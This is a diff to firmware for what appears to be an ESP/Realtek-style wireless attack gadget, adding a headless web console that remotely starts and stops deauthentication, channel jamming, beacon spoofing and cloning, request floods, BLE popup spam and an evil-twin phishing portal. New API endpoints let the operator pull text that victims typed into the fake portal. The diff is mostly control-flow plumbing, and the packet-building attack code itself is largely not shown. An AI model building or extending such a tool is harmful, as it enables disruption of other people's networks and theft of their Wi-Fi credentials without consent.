@@ -53,13 +53,17 @@ class __FlashStringHelper; // forward declaration for Arduino-style flash string
 // Display
 #include <Adafruit_GFX.h>
 #include <Adafruit_SSD1306.h>
-#include <U8g2_for_Adafruit_GFX.h>
 #include "mini_u8g2.h"
 MiniU8G2 u8g2_for_adafruit_gfx;
 #define SCREEN_WIDTH 128
 #define SCREEN_HEIGHT 64
 #define OLED_RESET -1
 Adafruit_SSD1306 display(SCREEN_WIDTH, SCREEN_HEIGHT, &Wire, OLED_RESET);
+// OLED 是否可用；无屏模式(WEBUI_HEADLESS_BOOT)下为 false，所有屏幕绘制路径需先判断
+bool g_displayReady = false;
+// 无屏 Web 控制台：网页请求扫描、扫描进行中标志
+bool g_webScanRequested = false;
+bool g_webScanning = false;
 // Face standby includes
 #include "face/Common.h"
 #include "face/Face.h"
@@ -158,12 +162,22 @@ void homeActionQuickCapture();
 // BLE actions (implemented in ble_features.h)
 void homeActionBleTest();
 void homeActionBlePopupTest();
+void bleStartWebTask(int kind);
+
+// ===== WebUI 任务调度 =====
+void handleWebClient(WiFiClient& client);
+void serviceWebDuringTask();
+void restoreWebUiChannel();
+void startAttackDetectWeb();
+void processAttackDetectWeb();
+void stopAttackDetectWeb();
+void startMonitorWeb();
+void processMonitorWeb();
+void stopMonitorWeb();
+bool isAnyTaskRunning();
 
 // 时钟/农历界面（实现在 clock_feature.h）
 void runClockScreen();
-// 流体演示（实现在 fluid_demo.h）
-void runFluidDemo();
-void homeActionFluidDemo();
 
 // VARIABLES
 typedef struct {
@@ -338,8 +352,7 @@ static const HomeMenuItem g_homeMenuItems[] = {
   {"快速抓包[Capture]",      homeActionQuickCapture},
   {"启动[Web UI]",           homeActionWebUI},
   {"蓝牙信标[BLE]",          homeActionBleTest},
-  {"蓝牙弹窗[BLE]",          homeActionBlePopupTest},
-  {"流体演示[FLIP]",          homeActionFluidDemo}
+  {"蓝牙弹窗[BLE]",          homeActionBlePopupTest}
 };
 static const int g_homeMenuCount = (int)(sizeof(g_homeMenuItems) / sizeof(g_homeMenuItems[0]));
 static inline int getHomeMaxItems() { return g_homeMenuCount; }
@@ -357,6 +370,34 @@ bool web_server_active = false;
 bool dns_server_active = false;
 // Handshake sniffer running flag (used by WebUI and handshake.h)
 bool hs_sniffer_running = false;
+
+// ===== WebUI 统一任务调度状态 =====
+enum WebTaskKind {
+  WTASK_NONE = 0,
+  WTASK_LINK_JAMMER,
+  WTASK_BEACON_TAMPER,
+  WTASK_REQUEST_FLOOD,
+  WTASK_BEACON_CLONE,
+  WTASK_BEACON_STABLE,
+  WTASK_BEACON_RANDOM,
+  WTASK_BLE,
+  WTASK_DEEP_SCAN
+};
+volatile bool g_taskStop = false;      // 阻塞式旧任务停止标志
+int g_pendingWebTask = WTASK_NONE;     // 等待主循环执行的任务
+int g_activeWebTask = WTASK_NONE;      // 当前正在执行的阻塞任务
+int g_pendingBleKind = 0;              // BLE 子任务编号
+bool g_deepScanRequested = false;
+bool g_deepScanning = false;
+bool g_phishingStartRequested = false;
+bool g_phishingStopRequested = false;
+bool g_restoreWebUIRequested = false;
+bool g_detectWebRunning = false;
+bool g_monitorWebRunning = false;
+unsigned long g_detectWebDwellStartMs = 0;
+bool g_detectWebSeenInDwell = false;
+unsigned long g_monitorWebLastHistMs = 0;
+unsigned long g_quickCaptureStartMs = 0;
 
 // 快速抓包相关变量
 bool quick_capture_active = false;
@@ -4109,9 +4150,9 @@ void processSingleAttack() {
     g_deauthState.lastLEDToggleMs = now;
   }
   
-  // 按钮检测（降低频率）
+  // 按钮检测（降低频率；无屏模式跳过，避免弹出不可见的确认框阻塞）
   if (now - g_deauthState.lastButtonCheckMs >= g_deauthState.buttonCheckInterval) {
-    if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+    if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
       if (showConfirmModal("确认停止攻击")) {
         stopAttack();
         return;
@@ -4221,7 +4262,7 @@ void processMultiAttack() {
   
   // 按钮检测（降低频率）
   if (now - g_deauthState.lastButtonCheckMs >= g_deauthState.buttonCheckInterval) {
-    if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+    if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
       if (showConfirmModal("确认停止攻击")) {
         stopAttack();
         return;
@@ -4348,7 +4389,7 @@ void processAutoSingleAttack() {
   
   // 按钮检测（降低频率）
   if (now - g_deauthState.lastButtonCheckMs >= g_deauthState.buttonCheckInterval) {
-    if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+    if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
       if (showConfirmModal("确认停止攻击")) {
         stopAttack();
         return;
@@ -4456,7 +4497,7 @@ void processAutoMultiAttack() {
   
   // 按钮检测（降低频率）
   if (now - g_deauthState.lastButtonCheckMs >= g_deauthState.buttonCheckInterval) {
-    if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+    if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
       if (showConfirmModal("确认停止攻击")) {
         stopAttack();
         return;
@@ -4580,7 +4621,7 @@ void processAllAttack() {
   
   // 按钮检测（降低频率）
   if (now - g_deauthState.lastButtonCheckMs >= g_deauthState.buttonCheckInterval) {
-    if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+    if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
       if (showConfirmModal("确认停止攻击")) {
         stopAttack();
         return;
@@ -4645,7 +4686,7 @@ void processBeaconDeauthAttack() {
   
   // 按钮检测（降低频率）
   if (now - g_deauthState.lastButtonCheckMs >= g_deauthState.buttonCheckInterval) {
-    if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+    if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
       if (showConfirmModal("确认停止攻击")) {
         stopAttack();
         return;
@@ -4874,8 +4915,9 @@ void RequestFlood() {
   AuthReqFrame arf; size_t arflen;
   AssocReqFrame asf; size_t asflen;
 
-  while (true) {
-    if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)) {
+  while (!g_taskStop) {
+    serviceWebDuringTask();
+    if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))) {
       digitalWrite(LED_R, LOW); digitalWrite(LED_G, LOW); digitalWrite(LED_B, LOW);
       delay(200);
       stabilizeButtonState();
@@ -4889,6 +4931,7 @@ void RequestFlood() {
 
     // 对每个目标进行攻击
     for (const auto& target : targets) {
+      if (g_taskStop) break;
       wext_set_channel(WLAN0_NAME, target.channel);
 
       // 更换随机STA MAC，构建并突发发送
@@ -4961,9 +5004,10 @@ void LinkJammer() {
 
 
 
-  while (true) {
+  while (!g_taskStop) {
+    serviceWebDuringTask();
     // 停止条件：OK/BACK 任意键 -> 确认
-    if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)) {
+    if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))) {
       digitalWrite(LED_R, LOW); digitalWrite(LED_G, LOW); digitalWrite(LED_B, LOW);
       delay(200);
       // 稳定按键状态，为确认弹窗做准备
@@ -4978,8 +5022,10 @@ void LinkJammer() {
     }
 
     for (int ch : channels) {
+      serviceWebDuringTask();
+      if (g_taskStop) return;
       // 在每个信道处理前检查按键状态
-      if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)) {
+      if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))) {
         digitalWrite(LED_R, LOW); digitalWrite(LED_G, LOW); digitalWrite(LED_B, LOW);
         delay(200);
         // 稳定按键状态，为确认弹窗做准备
@@ -5068,9 +5114,10 @@ void BeaconTamper() {
   channels.reserve(sizeof(allChannels)/sizeof(allChannels[0]));
   for (int ch : allChannels) channels.push_back(ch);
 
-  while (true) {
+  while (!g_taskStop) {
+    serviceWebDuringTask();
     // 停止条件：OK/BACK 任意键 -> 确认
-    if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)) {
+    if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))) {
       digitalWrite(LED_R, LOW); digitalWrite(LED_G, LOW); digitalWrite(LED_B, LOW);
       delay(200);
       // 稳定按键状态，为确认弹窗做准备
@@ -5085,8 +5132,10 @@ void BeaconTamper() {
     }
 
     for (int ch : channels) {
+      serviceWebDuringTask();
+      if (g_taskStop) return;
       // 在每个信道处理前检查按键状态
-      if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)) {
+      if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))) {
         digitalWrite(LED_R, LOW); digitalWrite(LED_G, LOW); digitalWrite(LED_B, LOW);
         delay(200);
         // 稳定按键状态，为确认弹窗做准备
@@ -5283,7 +5332,8 @@ void Beacon() {
   static unsigned long lastSSIDDrawMs = 0;
   bool singleTargetDrawn = false;
 
-  while (true) {
+  while (!g_taskStop) {
+    serviceWebDuringTask();
     unsigned long now = millis();
     
     if (now - prevBlink >= blinkInterval) {
@@ -5292,14 +5342,13 @@ void Beacon() {
       prevBlink = now;
     }
     
-    if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)){
+    if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))){
       digitalWrite(LED_R, LOW);
       digitalWrite(LED_G, LOW);
       digitalWrite(LED_B, LOW);
       delay(200);
       // 显示确认弹窗
       if (showConfirmModal("确认停止攻击")) {
-        BeaconMenu();
         break;
       }
       // 取消则继续攻击，重新启动LED
@@ -5377,7 +5426,8 @@ void StableBeacon() {
   static unsigned long lastSSIDDrawMs = 0;
   bool singleTargetDrawn = false;
 
-  while (true) {
+  while (!g_taskStop) {
+    serviceWebDuringTask();
     unsigned long now = millis();
     
     if (now - prevBlink >= blinkInterval) {
@@ -5386,14 +5436,13 @@ void StableBeacon() {
       prevBlink = now;
     }
     
-    if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)){
+    if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))){
       digitalWrite(LED_R, LOW);
       digitalWrite(LED_G, LOW);
       digitalWrite(LED_B, LOW);
       delay(200);
       // 显示确认弹窗
       if (showConfirmModal("确认停止攻击")) {
-        BeaconMenu();
         break;
       }
       // 取消则继续攻击，重新启动LED
@@ -5563,8 +5612,12 @@ void RandomBeacon() {
       if (include) targetChannels.push_back(channel);
     }
   }
+  if (targetChannels.empty()) {
+    for (int channel : allChannels) targetChannels.push_back(channel);
+  }
 
-  while (true) {
+  while (!g_taskStop) {
+    serviceWebDuringTask();
     unsigned long now = millis();
     
     if (now - prevBlink >= blinkInterval) {
@@ -5573,14 +5626,13 @@ void RandomBeacon() {
       prevBlink = now;
     }
     
-    if ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW)){
+    if (g_displayReady && ((digitalRead(BTN_OK) == LOW) || (digitalRead(BTN_BACK) == LOW))){
       digitalWrite(LED_R, LOW);
       digitalWrite(LED_G, LOW);
       digitalWrite(LED_B, LOW);
       delay(200);
       // 显示确认弹窗
       if (showConfirmModal("确认停止攻击")) {
-        BeaconMenu();
         break;
       }
       // 取消则继续攻击，重新启动LED
@@ -5796,7 +5848,7 @@ void StableAutoMulti() {
 
     // 按钮检查
     if (currentTime - buttonCheckTime >= buttonCheckInterval) {
-      if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+      if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
         digitalWrite(LED_R, LOW);
         digitalWrite(LED_G, LOW);
         digitalWrite(LED_B, LOW);
@@ -5839,7 +5891,7 @@ void StableAutoMulti() {
       if (channelBucketsCache.buckets[chIdx].empty()) continue;
       wext_set_channel(WLAN0_NAME, allChannels[chIdx]);
       for (const uint8_t *bssidPtr : channelBucketsCache.buckets[chIdx]) {
-        if (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW) {
+        if (g_displayReady && (digitalRead(BTN_OK) == LOW || digitalRead(BTN_BACK) == LOW)) {
           digitalWrite(LED_R, LOW);
           digitalWrite(LED_G, LOW);
           digitalWrite(LED_B, LOW);
@@ -6246,6 +6298,7 @@ void setup() {
   digitalWrite(LED_B, HIGH);
   Serial.println("通电蓝灯常亮 - 系统就绪");
   
+#if !WEBUI_HEADLESS_BOOT
   // 合并屏幕初始化
   initDisplay();
   
@@ -6257,6 +6310,9 @@ void setup() {
   // v[c] = '\0';
   
   titleScreen();
+#else
+  Serial.println("[HEADLESS] 无屏模式：跳过 OLED 与开机动画");
+#endif
   DEBUG_SER_INIT();
   
   Serial.println("初始化WiFi...");
@@ -6287,15 +6343,23 @@ void setup() {
 #endif
   // 移除未使用的 SelectedSSID/SSIDCh 初始化
 
+#if WEBUI_HEADLESS_BOOT
+  // 无屏模式：开机直接启动 WebUI 控制台（自建 AP）
+  Serial.println("[HEADLESS] 启动 WebUI 控制台...");
+  startWebUI();
+#else
   // 初始化完成：显示时间/农历，双击 UP 可跳过进入菜单
   runClockScreen();
+#endif
 }
 
 void initDisplay() {
   if (!display.begin(SSD1306_SWITCHCAPVCC, 0x3C)) {
     Serial.println(F("SSD1306 init failed"));
-    while (true);
+    g_displayReady = false;
+    return; // 屏幕异常不阻塞启动
   }
+  g_displayReady = true;
   u8g2_for_adafruit_gfx.begin(display);
   u8g2_for_adafruit_gfx.setFont(u8g2_font_ncenB14_tr); // 设置炫酷粗体字体
   display.clearDisplay();
@@ -6442,12 +6506,28 @@ static bool handleStandbyFaceLoop() {
  */
 void loop() {
   unsigned long currentTime = millis();
+
+  // 特殊模式（钓鱼等）停止后恢复 WebUI 控制台
+  if (g_restoreWebUIRequested && !web_ui_active && !web_test_active) {
+    g_restoreWebUIRequested = false;
+    Serial.println("[WebUI] 正在恢复 Web 控制台...");
+    startWebUI();
+    return;
+  }
   
   // 更新LED状态
   updateLEDs();
   
   // 处理非阻塞攻击
   if (g_deauthState.running) {
+    // 攻击期间继续响应 Web 控制台请求（状态查询、停止攻击）
+    if (web_ui_active && web_server_active) {
+      WiFiClient client = web_server.available();
+      if (client) {
+        handleWebClient(client);
+      }
+    }
+    if (!g_deauthState.running) return; // 网页已请求停止攻击
     switch (g_deauthState.mode) {
       case ATTACK_SINGLE:
         processSingleAttack();
@@ -6932,6 +7012,7 @@ void startWebUIServices(IPAddress apIp) {
 
 // 显示钓鱼状态信息
 void showPhishingStatus(const String& line1, const String& line2, int delayMs = 2000) {
+  if (!g_displayReady) { delay(delayMs); return; }
   display.clearDisplay();
   u8g2_for_adafruit_gfx.setFontMode(1);
   u8g2_for_adafruit_gfx.setForegroundColor(SSD1306_WHITE);
@@ -7054,6 +7135,14 @@ void performWebUIHealthCheck(unsigned long currentTime) {
 // 检查紧急停止组合键
 void checkEmergencyStop() {
   if (digitalRead(BTN_UP) == LOW && digitalRead(BTN_DOWN) == LOW && digitalRead(BTN_OK) == LOW) {
+#if WEBUI_HEADLESS_BOOT
+    // 无屏模式：组合键只停止攻击，保持 WebUI 运行，避免进入屏幕菜单
+    Serial.println("[Headless] 紧急停止：停止所有攻击");
+    g_webScanRequested = false;
+    if (g_deauthState.running) stopAttack();
+    stopAllAttacks();
+    stopAttackLED();
+#else
     if (web_test_active) {
       Serial.println("检测到紧急停止组合键，强制清理钓鱼资源...");
       forceCleanupWebTest();
@@ -7065,6 +7154,7 @@ void checkEmergencyStop() {
       // 显示紧急停止信息
       showPhishingStatus("Web UI紧急停止", "所有资源已清理", 3000);
     }
+#endif
     // 等待按键释放
     while (digitalRead(BTN_UP) == LOW || digitalRead(BTN_DOWN) == LOW || digitalRead(BTN_OK) == LOW) {
       delay(10);
@@ -7134,14 +7224,16 @@ void startWebUI() {
     delay(500); // 等待清理完成
   }
   
-  display.clearDisplay();
-  u8g2_for_adafruit_gfx.setFontMode(1);
-  u8g2_for_adafruit_gfx.setForegroundColor(SSD1306_WHITE);
-  
-  // 显示启动信息
-  u8g2_for_adafruit_gfx.setCursor(5, 15);
-  u8g2_for_adafruit_gfx.print("正在启动Web UI...");
-  display.display();
+  if (g_displayReady) {
+    display.clearDisplay();
+    u8g2_for_adafruit_gfx.setFontMode(1);
+    u8g2_for_adafruit_gfx.setForegroundColor(SSD1306_WHITE);
+    
+    // 显示启动信息
+    u8g2_for_adafruit_gfx.setCursor(5, 15);
+    u8g2_for_adafruit_gfx.print("正在启动Web UI...");
+    display.display();
+  }
   
   // 使用通用函数清理之前的服务
   Serial.println("清理之前的服务...");
@@ -7176,68 +7268,72 @@ void startWebUI() {
     startWebUILED();
     
     // 显示运行状态（按需求格式，SSID/密码居中或滚动）
-    display.clearDisplay();
-    {
-      const char* line1 = "192.168.1.1";
-      int w1 = u8g2_for_adafruit_gfx.getUTF8Width(line1);
-      int x1 = (display.width() - w1) / 2; if (x1 < 0) x1 = 0;
-      u8g2_for_adafruit_gfx.setCursor(x1, 10);
-      u8g2_for_adafruit_gfx.print(line1);
-    }
-    // SSID 行
-    {
-      String ssidLine = String("SSID: ") + String(WEB_UI_SSID);
-      int textW = u8g2_for_adafruit_gfx.getUTF8Width(ssidLine.c_str());
-      const int y = 25;
-      int x = 0;
-      if (textW <= display.width() - 2) {
-        x = (display.width() - textW) / 2; if (x < 0) x = 0;
-        u8g2_for_adafruit_gfx.setCursor(x, y);
-        u8g2_for_adafruit_gfx.print(ssidLine);
-      } else {
-        // 初次显示也采用滚动窗口方式，从0偏移开始
-        int startX = 0;
-        u8g2_for_adafruit_gfx.setCursor(2 - startX, y);
-        u8g2_for_adafruit_gfx.print(ssidLine);
-        u8g2_for_adafruit_gfx.setCursor(2 - startX + textW + 16, y);
-        u8g2_for_adafruit_gfx.print(ssidLine);
+    if (g_displayReady) {
+      display.clearDisplay();
+      {
+        const char* line1 = "192.168.1.1";
+        int w1 = u8g2_for_adafruit_gfx.getUTF8Width(line1);
+        int x1 = (display.width() - w1) / 2; if (x1 < 0) x1 = 0;
+        u8g2_for_adafruit_gfx.setCursor(x1, 10);
+        u8g2_for_adafruit_gfx.print(line1);
       }
-    }
-    // 密码 行
-    {
-      String pwdLine = String("密码: ") + String(WEB_UI_PASSWORD);
-      int textW = u8g2_for_adafruit_gfx.getUTF8Width(pwdLine.c_str());
-      const int y = 40;
-      int x = 0;
-      if (textW <= display.width() - 2) {
-        x = (display.width() - textW) / 2; if (x < 0) x = 0;
-        u8g2_for_adafruit_gfx.setCursor(x, y);
-        u8g2_for_adafruit_gfx.print(pwdLine);
-      } else {
-        int startX = 0;
-        u8g2_for_adafruit_gfx.setCursor(2 - startX, y);
-        u8g2_for_adafruit_gfx.print(pwdLine);
-        u8g2_for_adafruit_gfx.setCursor(2 - startX + textW + 16, y);
-        u8g2_for_adafruit_gfx.print(pwdLine);
+      // SSID 行
+      {
+        String ssidLine = String("SSID: ") + String(WEB_UI_SSID);
+        int textW = u8g2_for_adafruit_gfx.getUTF8Width(ssidLine.c_str());
+        const int y = 25;
+        int x = 0;
+        if (textW <= display.width() - 2) {
+          x = (display.width() - textW) / 2; if (x < 0) x = 0;
+          u8g2_for_adafruit_gfx.setCursor(x, y);
+          u8g2_for_adafruit_gfx.print(ssidLine);
+        } else {
+          // 初次显示也采用滚动窗口方式，从0偏移开始
+          int startX = 0;
+          u8g2_for_adafruit_gfx.setCursor(2 - startX, y);
+          u8g2_for_adafruit_gfx.print(ssidLine);
+          u8g2_for_adafruit_gfx.setCursor(2 - startX + textW + 16, y);
+          u8g2_for_adafruit_gfx.print(ssidLine);
+        }
       }
+      // 密码 行
+      {
+        String pwdLine = String("密码: ") + String(WEB_UI_PASSWORD);
+        int textW = u8g2_for_adafruit_gfx.getUTF8Width(pwdLine.c_str());
+        const int y = 40;
+        int x = 0;
+        if (textW <= display.width() - 2) {
+          x = (display.width() - textW) / 2; if (x < 0) x = 0;
+          u8g2_for_adafruit_gfx.setCursor(x, y);
+          u8g2_for_adafruit_gfx.print(pwdLine);
+        } else {
+          int startX = 0;
+          u8g2_for_adafruit_gfx.setCursor(2 - startX, y);
+          u8g2_for_adafruit_gfx.print(pwdLine);
+          u8g2_for_adafruit_gfx.setCursor(2 - startX + textW + 16, y);
+          u8g2_for_adafruit_gfx.print(pwdLine);
+        }
+      }
+      {
+        const char* line4 = "按下BACK退出";
+        int w4 = u8g2_for_adafruit_gfx.getUTF8Width(line4);
+        int x4 = (display.width() - w4) / 2; if (x4 < 0) x4 = 0;
+        u8g2_for_adafruit_gfx.setCursor(x4, 55);
+        u8g2_for_adafruit_gfx.print(line4);
+      }
+      display.display();
     }
-    {
-      const char* line4 = "按下BACK退出";
-      int w4 = u8g2_for_adafruit_gfx.getUTF8Width(line4);
-      int x4 = (display.width() - w4) / 2; if (x4 < 0) x4 = 0;
-      u8g2_for_adafruit_gfx.setCursor(x4, 55);
-      u8g2_for_adafruit_gfx.print(line4);
-    }
-    display.display();
     
     Serial.println("WebUI启动完成，等待客户端连接...");
     delay(3000);
   } else {
     Serial.println("WebUI AP模式启动失败!");
-    display.clearDisplay();
-    u8g2_for_adafruit_gfx.setCursor(5, 25);
-    u8g2_for_adafruit_gfx.print("Web UI启动失败!");
-    display.display();
+    if (g_displayReady) {
+      display.clearDisplay();
+      u8g2_for_adafruit_gfx.setCursor(5, 25);
+      u8g2_for_adafruit_gfx.print("Web UI启动失败!");
+      display.display();
+    }
     delay(2000);
   }
 }
@@ -7330,8 +7426,46 @@ void handleWebTestClient(WiFiClient& client) {
     }
   }
 
+  // 钓鱼模式 Web 控制接口（钓鱼 AP 下也可访问）
+  auto sendTestJson = [&](const String& json) {
+    String hdr = "HTTP/1.1 200 OK\r\n";
+    hdr += "Content-Type: application/json\r\n";
+    hdr += "Cache-Control: no-cache\r\n";
+    hdr += "Content-Length: " + String(json.length()) + "\r\n";
+    hdr += "Connection: close\r\n\r\n";
+    client.print(hdr);
+    client.print(json);
+  };
+  auto escTestJson = [](const String& s) {
+    String o;
+    for (size_t i = 0; i < s.length(); i++) {
+      char c = s[i];
+      if (c == '"' || c == '\\') { o += '\\'; o += c; }
+      else if (c == '\n') o += "\\n";
+      else if (c == '\r') o += "\\r";
+      else o += c;
+    }
+    return o;
+  };
+  if (path == "/api/phishing/status") {
+    String json = "{\"active\":true,\"ssid\":\"" + escTestJson(web_test_ssid_dynamic) +
+                  "\",\"style\":" + String(g_apSelectedPage) +
+                  ",\"submitted\":" + String((unsigned long)web_test_submitted_texts.size()) + "}";
+    sendTestJson(json);
+  } else if (path == "/api/phishing/data") {
+    String json = "{\"texts\":[";
+    for (size_t i = 0; i < web_test_submitted_texts.size(); i++) {
+      if (i) json += ",";
+      json += "\"" + escTestJson(web_test_submitted_texts[i]) + "\"";
+    }
+    json += "]}";
+    sendTestJson(json);
+  } else if (method == "POST" && path == "/api/phishing/stop") {
+    g_phishingStopRequested = true;
+    sendTestJson("{\"ok\":true}");
+  }
   // Captive Portal 常见探测端点：返回200并刷新到根，促使系统弹出门户
-  if (path == "/generate_204" || path == "/gen_204" || path == "/ncsi.txt" || path == "/hotspot-detect.html" || path.startsWith("/connecttest.txt") || path.startsWith("/library/test/success.html") || path.startsWith("/success.txt")) {
+  else if (path == "/generate_204" || path == "/gen_204" || path == "/ncsi.txt" || path == "/hotspot-detect.html" || path.startsWith("/connecttest.txt") || path.startsWith("/library/test/success.html") || path.startsWith("/success.txt")) {
     String body = "<html><head><meta http-equiv=\"refresh\" content=\"0; url=/\"></head><body></body></html>";
     String hdr = "HTTP/1.1 200 OK\r\n";
     hdr += "Content-Type: text/html\r\n";
@@ -7509,6 +7643,7 @@ void showAuthTextOnOLED(const String& text) {
 }
 // 公共弹窗：居中圆角矩形，黑底，按返回关闭
 void showModalMessage(const String& line1, const String& line2) {
+  if (!g_displayReady) { Serial.print("[Modal] "); Serial.println(line1); return; }
   const int rectW = 116;
   const int rectH = 36;
   const int rx = (display.width() - rectW) / 2;
@@ -7640,6 +7775,7 @@ bool showSelectSSIDConfirmModal() {
 
 // 确认弹窗：样式复用 showModalMessage，第一行居中，第二行左右各自提示
 bool showConfirmModal(const String& line1, const String& leftHint, const String& rightHint) {
+  if (!g_displayReady) { Serial.print("[Confirm] "); Serial.println(line1); return true; }
   const int rectW = 116;
   const int rectH = 40; // 比信息弹窗稍高以容纳第二行提示
   const int rx = (display.width() - rectW) / 2;
@@ -7696,10 +7832,416 @@ bool showConfirmModal(const String& line1, const String& leftHint, const String&
   }
 }
 
+// ============ 无屏 Web 控制台辅助 ============
+
+// 转义 JSON 字符串中的特殊字符
+static String jsonEscape(const String& s) {
+  String out;
+  out.reserve(s.length() + 8);
+  for (size_t i = 0; i < s.length(); i++) {
+    char c = s.charAt((int)i);
+    switch (c) {
+      case '"': out += "\\\""; break;
+      case '\\': out += "\\\\"; break;
+      case '\n': out += "\\n"; break;
+      case '\r': out += "\\r"; break;
+      case '\t': out += "\\t"; break;
+      default:
+        if ((unsigned char)c < 0x20) {
+          char buf[8];
+          snprintf(buf, sizeof(buf), "\\u%04x", (unsigned char)c);
+          out += buf;
+        } else {
+          out += c;
+        }
+        break;
+    }
+  }
+  return out;
+}
+
+// 发送 JSON 响应
+static void sendJsonResponse(WiFiClient& client, const String& json, int code = 200) {
+  String hdr = "HTTP/1.1 ";
+  hdr += (code == 200) ? "200 OK\r\n" : "400 Bad Request\r\n";
+  hdr += "Content-Type: application/json\r\n";
+  hdr += "Cache-Control: no-cache\r\n";
+  hdr += "Content-Length: " + String(json.length()) + "\r\n";
+  hdr += "Connection: close\r\n\r\n";
+  client.print(hdr);
+  client.print(json);
+}
+
+// ===== WebUI 任务调度与辅助 =====
+
+// 阻塞式旧功能运行期间，继续处理 Web 控制台请求（状态查询、停止等）
+void serviceWebDuringTask() {
+  if (!(web_ui_active && web_server_active)) return;
+  static unsigned long lastCheck = 0;
+  unsigned long now = millis();
+  if (now - lastCheck < 80) return;
+  lastCheck = now;
+  WiFiClient client = web_server.available();
+  if (client) handleWebClient(client);
+}
+
+// 任务结束或停止后，将射频恢复到 WebUI AP 信道
+void restoreWebUiChannel() {
+  if (web_ui_active) {
+    wext_set_channel(WLAN0_NAME, WEB_UI_CHANNEL);
+  }
+}
+
+// 是否有任务正在运行（用于阻止冲突的启动请求）
+bool isAnyTaskRunning() {
+  return g_deauthState.running || beaconAttackRunning || hs_sniffer_running || readyToSniff ||
+         web_test_active || g_webScanning || g_webScanRequested || g_deepScanRequested ||
+         g_deepScanning || g_pendingWebTask != WTASK_NONE || g_activeWebTask != WTASK_NONE ||
+         g_detectWebRunning || g_monitorWebRunning || quick_capture_active;
+}
+
+// 从提交的 x-www-form-urlencoded 请求体读取 key=value 参数
+static String getFormParam(const String& request, const char* key) {
+  int bodyPos = request.indexOf("\r\n\r\n");
+  if (bodyPos < 0) return String("");
+  String body = request.substring(bodyPos + 4);
+  String needle = String(key) + "=";
+  int pos = body.indexOf(needle);
+  if (pos < 0) return String("");
+  int end = body.indexOf('&', pos);
+  String val = body.substring(pos + needle.length(), end < 0 ? body.length() : end);
+  return urlDecode(val);
+}
+
+// 解析 idx=0,2,5 请求体并写入 SelectedVector/selectedFlags，返回选中数量
+static int parseSelectedIndicesFromBody(const String& request) {
+  int bodyPos = request.indexOf("\r\n\r\n");
+  if (bodyPos < 0) return (int)SelectedVector.size();
+  String body = request.substring(bodyPos + 4);
+  int ip = body.indexOf("idx=");
+  if (ip < 0) return (int)SelectedVector.size();
+  int end = body.indexOf('&', ip);
+  String idxParam = urlDecode(body.substring(ip + 4, end < 0 ? body.length() : end));
+  SelectedVector.clear();
+  selectedFlags.assign(scan_results.size(), 0);
+  int start = 0;
+  while (start < (int)idxParam.length()) {
+    int comma = idxParam.indexOf(',', start);
+    String token = (comma < 0) ? idxParam.substring(start) : idxParam.substring(start, comma);
+    int idx = token.toInt();
+    if (token.length() > 0 && idx >= 0 && idx < (int)scan_results.size()) {
+      bool exists = false;
+      for (size_t k = 0; k < SelectedVector.size(); k++) {
+        if (SelectedVector[k] == idx) { exists = true; break; }
+      }
+      if (!exists) {
+        SelectedVector.push_back(idx);
+        if ((size_t)idx < selectedFlags.size()) selectedFlags[(size_t)idx] = 1;
+      }
+    }
+    if (comma < 0) break;
+    start = comma + 1;
+  }
+  return (int)SelectedVector.size();
+}
+
+// 当前任务名称（供状态接口显示）
+static const char* activeTaskName() {
+  switch (g_activeWebTask) {
+    case WTASK_LINK_JAMMER: return "link_jammer";
+    case WTASK_BEACON_TAMPER: return "beacon_tamper";
+    case WTASK_REQUEST_FLOOD: return "request_flood";
+    case WTASK_BEACON_CLONE: return "beacon_clone";
+    case WTASK_BEACON_STABLE: return "beacon_clone_stable";
+    case WTASK_BEACON_RANDOM: return "beacon_random";
+    case WTASK_BLE: return "ble";
+    case WTASK_DEEP_SCAN: return "deep_scan";
+    default: break;
+  }
+  if (g_pendingWebTask != WTASK_NONE) {
+    switch (g_pendingWebTask) {
+      case WTASK_LINK_JAMMER: return "link_jammer";
+      case WTASK_BEACON_TAMPER: return "beacon_tamper";
+      case WTASK_REQUEST_FLOOD: return "request_flood";
+      case WTASK_BEACON_CLONE: return "beacon_clone";
+      case WTASK_BEACON_STABLE: return "beacon_clone_stable";
